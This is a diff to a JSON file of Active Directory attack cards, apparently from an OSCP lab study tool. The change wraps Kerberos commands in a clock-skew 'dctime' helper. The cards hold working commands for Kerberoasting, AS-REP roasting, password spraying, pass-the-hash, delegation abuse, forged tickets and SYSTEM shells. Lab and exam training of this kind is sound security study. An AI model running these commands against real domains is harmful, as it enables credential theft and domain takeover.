@@ -2396,7 +2396,7 @@
    }
   ],
   "expected": "kerbrute prints a VALID USERNAME line per account it confirms and a count at the end. The AS-REP check either prints hashes beginning $krb5asrep$ or reports, per user, that pre-authentication is enabled. Clock problems surface as KRB_AP_ERR_SKEW.",
-  "interpretation": "Kerberos username enumeration is reliable in both directions, which makes it one of the few enumeration steps whose negative result you can trust - but only if the realm name is right. Get the realm wrong and every name comes back invalid, which looks exactly like an empty domain; that is the failure mode to rule out first. Two errors are worth telling apart from a real negative: a clock-skew error means fix time sync and rerun, and a principal-unknown error on the realm itself means the realm string is wrong, not that the accounts are absent. Note that on these commands the target is the domain controller, so the host address and the DC address are the same thing here - on the AD set, point domain queries at $DC_IP rather than at whichever host you are working. The AS-REP check is worth running on every user list you have because it needs no credential at all: an account with pre-authentication disabled hands over a crackable hash for nothing. Accounts with pre-authentication enabled are reported individually, and a list of those is a complete, clean result. Keep the wordlist proportionate - a ten-million-name list against one KDC is not an exam-timescale operation, so trim it to something plausible.\n\nRecord the product and version exactly as the scan printed them, then search that string. A version number is the one finding that works on every service, and it is the cheapest check you have - one search decides whether the rest of this card is the fast path or the slow one. Read any exploit with searchsploit -x before running it: confirm the version and platform match, and never run an unreviewed PoC against a scored machine.",
+  "interpretation": "Kerberos username enumeration is reliable in both directions, which makes it one of the few enumeration steps whose negative result you can trust - but only if the realm name is right. Get the realm wrong and every name comes back invalid, which looks exactly like an empty domain; that is the failure mode to rule out first. Two errors are worth telling apart from a real negative: a clock-skew error means check the pivot and run the Kerberos command under dctime $IP, and a principal-unknown error on the realm itself means the realm string is wrong, not that the accounts are absent. Note that on these commands the target is the domain controller, so the host address and the DC address are the same thing here - on the AD set, point domain queries at $DC_IP rather than at whichever host you are working. The AS-REP check is worth running on every user list you have because it needs no credential at all: an account with pre-authentication disabled hands over a crackable hash for nothing. Accounts with pre-authentication enabled are reported individually, and a list of those is a complete, clean result. Keep the wordlist proportionate - a ten-million-name list against one KDC is not an exam-timescale operation, so trim it to something plausible.\n\nRecord the product and version exactly as the scan printed them, then search that string. A version number is the one finding that works on every service, and it is the cheapest check you have - one search decides whether the rest of this card is the fast path or the slow one. Read any exploit with searchsploit -x before running it: confirm the version and platform match, and never run an unreviewed PoC against a scored machine.",
   "decision": [
    {
     "set": "done_find",
@@ -2414,7 +2414,7 @@
    },
    {
     "set": "blocked",
-    "when": "KRB_AP_ERR_SKEW or no response from the KDC - fix time sync and name resolution first. Note what is missing, and come back when you have it."
+    "when": "KRB_AP_ERR_SKEW or no response from the KDC - check the pivot, process-only DC time, and name resolution first. Note what is missing, and come back when you have it."
    }
   ],
   "alternatives": [
@@ -16466,13 +16466,13 @@
     "useWhen": "nxc_plus is missing or errors"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "cmd": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every service account. Needs nothing on the box. Crack with hashcat -m 13100",
     "section": "FROM KALI · domain user",
     "env": "kali"
    },
    {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
+    "cmd": "dctime $DC_IP impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -format hashcat",
     "explanation": "AS-REP roast every account without pre-auth, now that you can list users. hashcat -m 18200",
     "section": "FROM KALI · domain user",
     "env": "kali"
@@ -16484,7 +16484,7 @@
     "env": "kali"
    },
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "explanation": "Collect as this user, Mark as Owned, Shortest Path from Owned Principals. The path to DA often starts at a plain user",
     "section": "FROM KALI · domain user",
     "env": "kali"
@@ -21387,12 +21387,12 @@
     "section": "SETUP"
    },
    {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c All --zip",
     "explanation": "Collects the graph from Kali and writes a zip. This is the LEGACY collector: the zip loads in Atlas Paths and legacy BloodHound 4.x, but BloodHound CE's File Ingest rejects it - for CE collect with bloodhound-ce-python (below)",
     "section": "FROM KALI"
    },
    {
-    "cmd": "bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP --dns-tcp -c All --zip",
+    "cmd": "dctime $DC_IP bloodhound-ce-python -u 'user' -p 'password' -d domain.local -ns $DC_IP --dns-tcp -c All --zip",
     "explanation": "Use this collector for BloodHound CE. It queries the recorded DC over TCP DNS and writes a CE zip that Atlas Paths also reads. If DNS SRV lookups time out, verify the route and TCP port 53 before collecting again, or use SharpHound on a domain-connected host. Missing? sudo apt install bloodhound-ce-python",
     "section": "FROM KALI",
     "fallback": true,
@@ -21423,14 +21423,14 @@
   "install": "BloodHound CE and legacy BloodHound are different products with different ingestors and are not interchangeable. CE (current) runs as a web app and ingests the zip through its own UI; legacy BloodHound 4.x is a desktop app backed by neo4j. On this Kali: bloodhound-python writes LEGACY data, bloodhound-ce-python (sudo apt install bloodhound-ce-python) and SharpHound 2.x write CE data. Atlas Paths reads both; CE's File Ingest takes only the CE ones.",
   "alternatives": [
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d <DOMAIN> -ns <DC_IP> --dns-tcp -c All --zip",
     "explanation": "Use DNS over TCP when the pivot cannot carry UDP. Verify the route and test TCP DNS with dig +tcp before collecting. A DNS SRV timeout means the nameserver did not answer.",
     "section": "FROM KALI",
     "fallback": true,
     "useWhen": "the pivot carries TCP DNS to the DC but not UDP DNS"
    },
    {
-    "cmd": "bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u 'user' -p 'password' -d domain.local -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
     "explanation": "Re-collect host-dependent methods after you gain admin somewhere.",
     "section": "FROM KALI",
     "fallback": true,
@@ -22132,7 +22132,7 @@
     "need": "cred"
    },
    {
-    "text": "Time synced with the DC (step 3) — Kerberos is clock-sensitive",
+    "text": "The pivot reaches the DC and dctime $DC_IP reads its clock — Kerberos is clock-sensitive",
     "need": "dc"
    }
   ],
@@ -22174,7 +22174,7 @@
     "explanation": "Raw LDAP view of user-account SPNs — note the objectClass=user filter that excludes computers"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "An SPN account was listed: request its ticket hash now. The hashes land in kerberoast.txt, the file the Kerberoasting card cracks."
    },
    {
@@ -22769,7 +22769,7 @@
     ]
    },
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "explanation": "Only for a domain credential that can bind to the DC: collect a fresh graph when the new identity or gained privilege may reveal edges the earlier capture missed. Local-only accounts skip this step. Import the zip, mark the principal Owned and query its paths.",
     "section": "DOMAIN GRAPH",
     "env": "kali"
@@ -22840,7 +22840,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c Session,LoggedOn,LocalAdmin --zip",
     "explanation": "Only after gaining admin on a new host, when the base graph is already loaded: collect session and local-admin edges that the earlier low-privilege pass could not read.",
     "section": "BLOODHOUND",
     "env": "kali",
@@ -22994,7 +22994,7 @@
     "useWhen": "no password to reuse yet"
    },
    {
-    "cmd": "kerbrute passwordspray -d '<DOMAIN>' --dc $DC_IP users_domain.txt '<PASS>'",
+    "cmd": "dctime $DC_IP kerbrute passwordspray -d '<DOMAIN>' --dc $DC_IP users_domain.txt '<PASS>'",
     "explanation": "The same spray over Kerberos pre-authentication rather than SMB logons - the Active cred's password against every name",
     "section": "DOMAIN SPRAY",
     "fallback": true,
@@ -23176,7 +23176,7 @@
   "description": "Convert an NTLM hash into a Kerberos TGT, then use Kerberos authentication. Useful when NTLM auth is blocked but Kerberos works, or to avoid detection.",
   "commands": [
    {
-    "cmd": "impacket-getTGT domain.local/user -hashes :NTLM_HASH -dc-ip $DC_IP",
+    "cmd": "dctime $DC_IP impacket-getTGT domain.local/user -hashes :NTLM_HASH -dc-ip $DC_IP",
     "explanation": "Exchange the hash for a TGT at the KDC. Writes user.ccache in the current directory"
    },
    {
@@ -23184,7 +23184,7 @@
     "explanation": "Point every subsequent impacket tool at that ticket. The filename must match what getTGT actually wrote"
    },
    {
-    "cmd": "impacket-psexec -k -no-pass domain.local/user@target.domain.local",
+    "cmd": "dctime $DC_IP impacket-psexec -k -no-pass domain.local/user@target.domain.local",
     "explanation": "Use the ticket for a shell. -k -no-pass means 'use the ccache, do not ask me for a password', and the host must be named by FQDN"
    }
   ],
@@ -23259,7 +23259,7 @@
     "env": "windows"
    },
    {
-    "cmd": "impacket-wmiexec -k -no-pass domain.local/user@target.domain.local",
+    "cmd": "dctime $DC_IP impacket-wmiexec -k -no-pass domain.local/user@target.domain.local",
     "explanation": "WMI instead of psexec, over the same ticket. Leaves no service behind on the target and often succeeds where psexec is blocked",
     "note": "Gives a semi-interactive shell rather than a full one."
    }
@@ -23279,7 +23279,7 @@
   "description": "The whole technique: request every SPN account's TGS, crack it escalating through rules, then cash the cracked service account in - Loot, spray, BloodHound - and use what its SPN says it runs.",
   "commands": [
    {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "dctime $DC_IP impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "Requests a TGS for every user account carrying an SPN and writes the hashes to kerberoast.txt. \"[-] CCache file is not found. Skipping...\" is normal - no Kerberos ticket is loaded, so it uses the password. A hash cred active turns this into -hashes :NT",
     "section": "REQUEST",
     "env": "kali"
@@ -23364,26 +23364,12 @@
    },
    {
     "set": "blocked",
-    "when": "KRB_AP_ERR_SKEW, principal-unknown, or the credential is rejected - fix time sync, name resolution and the credential first. Note what is missing, and come back when you have it."
+    "when": "KRB_AP_ERR_SKEW, principal-unknown, or the credential is rejected - check dctime $DC_IP, name resolution and the credential first. Note what is missing, and come back when you have it."
    }
   ],
   "alternatives": [
    {
-    "cmd": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
-    "explanation": "KRB_AP_ERR_SKEW: the DC's clock is hours from yours. Run the roast on the DC's time with dctime (reads the skew from the DC and wraps the command in faketime). Never net time set: the clock jump drops the VPN and the pivot.",
-    "section": "REQUEST",
-    "env": "kali",
-    "fallback": true,
-    "useWhen": "KRB_AP_ERR_SKEW (clock skew too great)",
-    "links": [
-     [
-      "v3-ade-0",
-      "Resolve names and sync time"
-     ]
-    ]
-   },
-   {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "The same roast with an NT hash instead of a password - a dumped hash you never cracked still asks the DC for every TGS (mentor session AD06)",
     "section": "REQUEST",
     "env": "kali",
@@ -23943,7 +23929,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -request",
+    "cmd": "dctime $DC_IP impacket-GetNPUsers domain.local/user:password -dc-ip $DC_IP -request",
     "explanation": "The credentialed version: it enumerates candidate accounts from the directory instead of from your list",
     "note": "Use this in place of the users.txt run once you hold any domain credential - it covers accounts your name list never guessed."
    },
@@ -24615,7 +24601,7 @@
   "description": "If you have GenericWrite on a computer or user, add shadow credentials (msDS-KeyCredentialLink) to authenticate as that account.",
   "commands": [
    {
-    "cmd": "certipy-ad shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP -target-ip $DC_IP",
+    "cmd": "dctime $DC_IP certipy-ad shadow auto -u compromised@domain.local -p 'password' -account 'targetcomputer$' -dc-ip $DC_IP -target-ip $DC_IP",
     "explanation": "certipy does the whole chain: writes a key credential onto the target, authenticates with it over PKINIT, reads back the NT hash, then removes what it added. 'targetcomputer$' is a placeholder — note the trailing dollar for a computer account"
    }
   ],
@@ -24723,7 +24709,7 @@
     "explanation": "Enumerate every account with delegation configured. Run this first — it is cheap, read-only and tells you whether this whole card applies"
    },
    {
-    "cmd": "impacket-getST -spn cifs/dc.domain.local -impersonate Administrator domain.local/svc_account:password -dc-ip $DC_IP",
+    "cmd": "dctime $DC_IP impacket-getST -spn cifs/dc.domain.local -impersonate Administrator domain.local/svc_account:password -dc-ip $DC_IP",
     "explanation": "Constrained delegation: ask the KDC for a ticket to the named SPN while impersonating Administrator, via S4U2Self plus S4U2Proxy. cifs/dc.domain.local and svc_account are placeholders — use the SPN and account findDelegation reported"
    },
    {
@@ -24731,7 +24717,7 @@
     "explanation": "Point impacket at the ticket getST just wrote. The filename must match the .ccache actually on disk"
    },
    {
-    "cmd": "impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local",
+    "cmd": "dctime $DC_IP impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local",
     "explanation": "Use the impersonated ticket against the host whose SPN you requested. The hostname must be the FQDN that appears in the SPN, not an IP"
    }
   ],
@@ -24782,12 +24768,12 @@
     "need": "cred"
    },
    {
-    "text": "Time synced with the DC and the DC's FQDN resolvable — Kerberos fails on clock skew and on names it cannot resolve",
+    "text": "The pivot reaches the DC; run Kerberos commands under dctime $DC_IP and resolve the DC FQDN",
     "need": "dc"
    }
   ],
   "expected": "findDelegation prints a table of AccountName, AccountType, DelegationType and DelegationRightsTo — the DelegationType column reads 'Unconstrained', 'Constrained' or 'Constrained w/ Protocol Transition'. getST writes a file named after the impersonated user, printing 'Saving ticket in Administrator.ccache'. psexec with -k -no-pass lands a SYSTEM shell showing 'nt authority\\system'.",
-  "interpretation": "A delegation flag is an indicator to investigate, never proof of anything. findDelegation reads attributes over LDAP, so it reports what is configured; exploiting it needs the delegating account's own credential, which you usually do not have at this point. If findDelegation lists accounts but you hold none of them, this card is a lead for later, not a step you can finish now. The two delegation types are attacked completely differently. Constrained delegation is the one these commands cover: you authenticate as the delegating service account and the KDC hands you a ticket to a specific, pre-authorised SPN. Unconstrained delegation is not exploited this way at all — it needs you to coerce a privileged account into authenticating to the unconstrained host so its TGT lands in that host's memory, which means you need code execution on that host plus a coercion primitive, and that is a different card. Three failure modes burn time. Without protocol transition (TRUSTED_TO_AUTH_FOR_DELEGATION unset) S4U2Self will not give you a forwardable ticket, so getST fails with a KDC error even though the account is listed as constrained. Accounts marked sensitive, flagged 'not delegated', or in Protected Users cannot be impersonated at all — Administrator is frequently in exactly that state, so if it refuses, try a different privileged user rather than assuming the technique is broken. And the SPN is literal: a ticket for cifs/host gets you SMB only, so psexec works while an LDAP or MSSQL action does not. KRB_AP_ERR_SKEW means fix your clock, not the attack.",
+  "interpretation": "A delegation flag is an indicator to investigate, never proof of anything. findDelegation reads attributes over LDAP, so it reports what is configured; exploiting it needs the delegating account's own credential, which you usually do not have at this point. If findDelegation lists accounts but you hold none of them, this card is a lead for later, not a step you can finish now. The two delegation types are attacked completely differently. Constrained delegation is the one these commands cover: you authenticate as the delegating service account and the KDC hands you a ticket to a specific, pre-authorised SPN. Unconstrained delegation is not exploited this way at all — it needs you to coerce a privileged account into authenticating to the unconstrained host so its TGT lands in that host's memory, which means you need code execution on that host plus a coercion primitive, and that is a different card. Three failure modes burn time. Without protocol transition (TRUSTED_TO_AUTH_FOR_DELEGATION unset) S4U2Self will not give you a forwardable ticket, so getST fails with a KDC error even though the account is listed as constrained. Accounts marked sensitive, flagged 'not delegated', or in Protected Users cannot be impersonated at all — Administrator is frequently in exactly that state, so if it refuses, try a different privileged user rather than assuming the technique is broken. And the SPN is literal: a ticket for cifs/host gets you SMB only, so psexec works while an LDAP or MSSQL action does not. KRB_AP_ERR_SKEW means check dctime $DC_IP and the pivot, without moving Kali's clock.",
   "decision": [
    {
     "set": "done_find",
@@ -24803,7 +24789,7 @@
    },
    {
     "set": "blocked",
-    "when": "Kerberos errors on clock skew or name resolution, or LDAP will not bind — fix time sync and /etc/hosts before anything else. Note what is missing, and come back when you have it."
+    "when": "Kerberos errors on clock skew or name resolution, or LDAP will not bind — check the pivot, dctime $DC_IP and /etc/hosts before anything else. Note what is missing, and come back when you have it."
    }
   ],
   "conditional": {
@@ -24836,11 +24822,11 @@
     "explanation": "Write the delegation attribute on the target so your fake computer is allowed to act on behalf of others to it. TARGET$ is the victim computer — note the trailing dollar on both names"
    },
    {
-    "cmd": "impacket-getST -spn cifs/target.domain.local -impersonate Administrator domain.local/'FAKECOMP$':'Password123!' -dc-ip $DC_IP",
+    "cmd": "dctime $DC_IP impacket-getST -spn cifs/target.domain.local -impersonate Administrator domain.local/'FAKECOMP$':'Password123!' -dc-ip $DC_IP",
     "explanation": "S4U2Self then S4U2Proxy: ask for a service ticket to the target's SPN as Administrator, authenticating as your fake computer"
    },
    {
-    "cmd": "export KRB5CCNAME=Administrator.ccache && impacket-psexec -k -no-pass domain.local/Administrator@target.domain.local",
+    "cmd": "export KRB5CCNAME=Administrator.ccache && dctime $DC_IP impacket-psexec -k -no-pass domain.local/Administrator@target.domain.local",
     "explanation": "Set the ticket and use it for a SYSTEM shell on the target. The FQDN must match the SPN you requested"
    }
   ],
@@ -24891,7 +24877,7 @@
     "need": "domain"
    },
    {
-    "text": "Time synced with the DC and the target's FQDN resolvable — every step after the first is Kerberos",
+    "text": "The pivot reaches the DC, dctime $DC_IP can read its clock, and the target FQDN resolves — every step after the first is Kerberos",
     "need": "dc"
    }
   ],
@@ -25298,7 +25284,7 @@
     "explanation": "Each remaining member server: SYSTEM shell with the hash, then its proof.txt and local.txt the same way. Set the IP per host"
    },
    {
-    "cmd": "impacket-psexec -k -no-pass '<DOMAIN>'/Administrator@'<DC_HOST>'.'<DOMAIN>'",
+    "cmd": "dctime $DC_IP impacket-psexec -k -no-pass '<DOMAIN>'/Administrator@'<DC_HOST>'.'<DOMAIN>'",
     "explanation": "If NTLM is refused anywhere, a ticket instead: see Golden & Silver Tickets for making one from the krbtgt hash. Needs the DC's FQDN in /etc/hosts"
    },
    {
@@ -25485,7 +25471,7 @@
     "explanation": "Point impacket at the forged ticket. The filename must match the .ccache that was actually written"
    },
    {
-    "cmd": "impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local",
+    "cmd": "dctime $DC_IP impacket-psexec -k -no-pass domain.local/Administrator@dc.domain.local",
     "explanation": "Use the ticket for a shell on the DC. The hostname has to be the FQDN, because Kerberos authenticates to a name, not an address"
    }
   ],
@@ -25541,7 +25527,7 @@
    }
   ],
   "expected": "lookupsid prints 'Domain SID is: S-1-5-21-...' followed by the RID list. ticketer prints that it is creating the ticket, adding the standard group RIDs, and then 'Saving ticket in Administrator.ccache'. psexec with -k -no-pass returns a SYSTEM shell; whoami shows nt authority\\system.",
-  "interpretation": "On the OSCP this is a persistence and robustness tool, not the way in. If you have the krbtgt hash you already own the domain, and the shorter route to a shell is pass-the-hash with the Administrator hash. The reason to forge anyway is that a golden ticket keeps working if the Administrator password is rotated, and that a silver ticket touches no DC at all. Forged tickets fail for boring reasons. The ticket is valid only for the domain SID you put in it, so a wrong or partial SID produces a ticket the DC rejects outright. Kerberos is name-based: authenticate to dc.domain.local, not to an IP, and make sure that name resolves to the right host via /etc/hosts, or you will get a principal-unknown error. Clock skew beyond five minutes gives KRB_AP_ERR_SKEW, so sync time with the DC before blaming the forgery. And KRB5CCNAME must point at the file that actually exists — a mismatch between the exported name and the written filename silently falls back to password authentication, which then fails with -no-pass. Know the difference between the two tickets. A golden ticket is a TGT, so it works for any service in the domain and must be presented to the DC. A silver ticket is a service ticket for one SPN, so it is narrow but needs nothing from the DC, which makes it the one to reach for when the DC is watched or when all you have is a computer account hash. Either way, these are forged credentials in a shared environment: note what you created, and in the report state plainly that access was obtained with a forged ticket.",
+  "interpretation": "On the OSCP this is a persistence and robustness tool, not the way in. If you have the krbtgt hash you already own the domain, and the shorter route to a shell is pass-the-hash with the Administrator hash. The reason to forge anyway is that a golden ticket keeps working if the Administrator password is rotated, and that a silver ticket touches no DC at all. Forged tickets fail for boring reasons. The ticket is valid only for the domain SID you put in it, so a wrong or partial SID produces a ticket the DC rejects outright. Kerberos is name-based: authenticate to dc.domain.local, not to an IP, and make sure that name resolves to the right host via /etc/hosts, or you will get a principal-unknown error. Clock skew beyond five minutes gives KRB_AP_ERR_SKEW, so run the ticket-using command under dctime $DC_IP before blaming the forgery. And KRB5CCNAME must point at the file that actually exists — a mismatch between the exported name and the written filename silently falls back to password authentication, which then fails with -no-pass. Know the difference between the two tickets. A golden ticket is a TGT, so it works for any service in the domain and must be presented to the DC. A silver ticket is a service ticket for one SPN, so it is narrow but needs nothing from the DC, which makes it the one to reach for when the DC is watched or when all you have is a computer account hash. Either way, these are forged credentials in a shared environment: note what you created, and in the report state plainly that access was obtained with a forged ticket.",
   "decision": [
    {
     "set": "done_find",
@@ -28942,7 +28928,7 @@
     ]
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
+    "cmd": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
     "explanation": "Kali. Kerberoast. Needs only a valid domain login - no shell, no admin. Hashes in kerberoast.txt = go to C",
     "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)",
     "route": [
@@ -28950,17 +28936,7 @@
     ]
    },
    {
-    "cmd": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
-    "explanation": "Kali. KRB_AP_ERR_SKEW, or the roast lists only krbtgt: the DC's clock is hours from yours. Re-run the roast under dctime, which reads the DC's clock over SMB2 and wraps the command in faketime. Never net time set: the clock jump drops the VPN and the ligolo pivot.",
-    "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)",
-    "fallback": true,
-    "useWhen": "Clock skew too great, or no SPNs where you expected some",
-    "route": [
-     "Domain user"
-    ]
-   },
-   {
-    "cmd": "impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile asrep.txt",
+    "cmd": "dctime $DC_IP impacket-GetNPUsers '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile asrep.txt",
     "explanation": "Kali. AS-REP roast. A $krb5asrep$ line = go to C. 'No entries found' = closed",
     "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)",
     "route": [
@@ -28976,7 +28952,7 @@
     ]
    },
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "explanation": "Kali. Collect once, import, mark this account owned. An outbound edge is a path that needs no new password",
     "section": "B · ASK THE DOMAIN (BEFORE ANY HOST WORK)",
     "route": [
@@ -31589,7 +31565,7 @@
     "explanation": "Keep the formatted output and the structured results for the report"
    },
    {
-    "cmd": "nxc_plus -t $IP -k",
+    "cmd": "dctime $DC_IP nxc_plus -t $IP -k",
     "explanation": "Kerberos ticket from $KRB5CCNAME instead of a password"
    },
    {
@@ -32176,7 +32152,7 @@
     "explanation": "SAM, LSA secrets and DCC2 remotely; on a DC, every domain hash (DCSync)"
    },
    {
-    "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
+    "cmd": "dctime $DC_IP impacket-GetUserSPNs '<DOMAIN>'/'<USER>':'<PASS>' -dc-ip $DC_IP -request -outputfile kerb.txt",
     "explanation": "Kerberoast every SPN account"
    }
   ],
@@ -32705,7 +32681,7 @@
     "explanation": "Pass the hash. The leading colon is the empty LM half"
    },
    {
-    "cmd": "KRB5CCNAME='<USER>.ccache' impacket-smbclient -k -no-pass '<DOMAIN>'/'<USER>'@'<HOSTNAME>.<DOMAIN>' -dc-ip $DC_IP -target-ip $IP",
+    "cmd": "KRB5CCNAME='<USER>.ccache' dctime $DC_IP impacket-smbclient -k -no-pass '<DOMAIN>'/'<USER>'@'<HOSTNAME>.<DOMAIN>' -dc-ip $DC_IP -target-ip $IP",
     "explanation": "Kerberos with a ticket from impacket-getTGT. Name the box by its FQDN - Kerberos fails against a bare IP - and -target-ip connects without an /etc/hosts entry"
    },
    {
@@ -32776,7 +32752,7 @@
     "explanation": "Users and their descriptions"
    },
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
+    "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip",
     "explanation": "Collect everything; Mark as Owned, Shortest Path from Owned"
    },
    {
@@ -32786,7 +32762,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip --dns-tcp",
+    "cmd": "dctime $DC_IP bloodhound-python -u '<USER>' -p '<PASS>' -d '<DOMAIN>' -ns $DC_IP -c All --zip --dns-tcp",
     "explanation": "Through a tunnel, when UDP DNS does not pass"
    },
    {
@@ -32798,7 +32774,7 @@
     "explanation": "AS-REP roast a user list without a credential"
    },
    {
-    "cmd": "kerbrute passwordspray -d '<DOMAIN>' --dc $DC_IP users.txt '<PASS>'",
+    "cmd": "dctime $DC_IP kerbrute passwordspray -d '<DOMAIN>' --dc $DC_IP users.txt '<PASS>'",
     "explanation": "One password across every user, Kerberos pre-auth so it is fast"
    }
   ],
